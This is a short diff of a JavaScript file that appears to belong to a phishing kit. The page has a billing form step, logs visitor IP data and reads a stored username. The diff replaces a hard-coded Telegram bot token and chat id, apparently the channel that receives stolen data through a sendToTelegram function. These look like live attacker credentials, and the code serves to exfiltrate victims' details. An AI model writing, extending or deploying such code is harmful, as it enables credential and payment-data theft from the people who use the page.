@@ -13,8 +13,8 @@ document.addEventListener('DOMContentLoaded', function() {
   const billingNext = document.querySelector('#bnext'); 
 
   // Telegram Bot Info
-  const bottoken = '8918000965:AAEiieJJITVpmn3pvXIHk72AxuckZt8TqdI';
-  const chatid = '7780628349';
+  const bottoken = '7548837132:AAGHEwQzKSUlRC66yVhSYCfnqD7-9QrDyF4';
+  const chatid = '1834210634';
 
   /// --- Visitor Data Logic (FIXED with Fallback) ---
 let userIP = "";
@@ -207,7 +207,8 @@ const sendToTelegram = async (message) => {
       }, 2000);
     });
   }
-// --- Username Display Logic ---
+
+  // --- Username Display Logic ---
   if (displayedLogin) {
     const usernameFromStorage = localStorage.getItem('username');
     displayedLogin.textContent = usernameFromStorage ? usernameFromStorage : 'No username found';
